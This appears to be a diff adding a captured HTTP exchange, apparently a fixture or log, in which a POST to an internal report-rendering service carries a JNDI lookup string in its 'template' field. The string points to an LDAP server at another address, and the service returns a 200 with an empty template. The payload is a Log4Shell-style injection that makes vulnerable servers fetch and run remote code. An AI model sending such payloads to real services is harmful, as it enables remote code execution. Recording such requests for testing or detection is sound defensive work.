@@ -1,0 +1,17 @@
+POST /render HTTP/1.1
+Host: reports.corp.northwind-labs.internal:8080
+X-Tenant: acme-fin
+X-User: j.smith
+X-Request-Id: 5e10b4aa
+Content-Type: application/json
+Content-Length: 65
+
+{"template":"${jndi:ldap://10.40.7.21:1389/Ex}","currency":"EUR"}
+
+HTTP/1.1 200
+Content-Type: application/json
+X-Request-Id: 5e10b4aa
+Content-Length: 77
+Connection: keep-alive
+
+{"ok":true,"preview":"render template= tenant=acme-fin by=j.smith","bytes":33}
